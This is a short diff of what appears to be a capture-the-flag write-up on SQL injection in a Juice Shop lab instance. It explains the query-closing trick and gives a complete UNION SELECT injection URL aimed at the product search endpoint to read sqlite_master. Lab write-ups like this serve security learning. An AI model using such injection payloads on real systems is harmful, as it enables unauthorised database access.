@@ -16,6 +16,3 @@
 - `')`closes the original query
 - `UNION SELECT` combines results from Users table
 - Url: `https://ctf.juice.cyber.epitest.eu/rest/products/search?q=')) UNION SELECT '1', '2', '3', '4', '5', '6', '7', '8', '9' FROM sqlite_master--`
-
-### Flag
-- 
